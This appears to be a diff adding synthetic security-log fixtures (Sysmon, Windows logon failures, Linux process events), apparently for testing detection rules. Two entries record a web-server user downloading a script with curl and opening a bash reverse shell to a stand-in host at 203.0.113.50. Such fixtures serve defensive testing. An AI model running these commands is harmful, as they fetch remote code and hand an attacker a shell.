@@ -1,0 +1,6 @@
+{"@timestamp":"2026-11-29T09:58:12Z","EventID":1,"Channel":"Microsoft-Windows-Sysmon/Operational","Computer":"ws-014","User":"CORP\\alice","Image":"C:\\Windows\\System32\\notepad.exe","CommandLine":"notepad.exe C:\\Users\\alice\\todo.txt","ParentImage":"C:\\Windows\\explorer.exe","os":"windows","org":"acme"}
+{"@timestamp":"2026-11-29T10:00:00Z","EventID":4625,"Channel":"Security","Computer":"dc-01","TargetUserName":"bob","IpAddress":"203.0.113.7","os":"windows","svc":"security","org":"acme"}
+{"@timestamp":"2026-11-29T10:00:40Z","EventID":4625,"Channel":"Security","Computer":"dc-01","TargetUserName":"bob","IpAddress":"203.0.113.7","os":"windows","svc":"security","org":"acme"}
+{"@timestamp":"2026-11-29T11:02:10Z","host":{"name":"edge-01"},"user":{"name":"www-data"},"process":{"executable":"/usr/bin/curl","command_line":"curl -s http://203.0.113.50/x.sh -o /tmp/x.sh","parent":{"executable":"/usr/sbin/nginx"}}}
+{"@timestamp":"2026-11-29T11:02:14Z","host":{"name":"edge-01"},"user":{"name":"www-data"},"process":{"executable":"/usr/bin/bash","command_line":"bash -i >& /dev/tcp/203.0.113.50/4444 0>&1","parent":{"executable":"/usr/bin/sh"}}}
+{"@timestamp":"2026-11-29T11:05:00Z","host":{"name":"edge-01"},"user":{"name":"root"},"process":{"executable":"/usr/bin/systemctl","command_line":"systemctl status nginx","parent":{"executable":"/usr/bin/bash"}}}
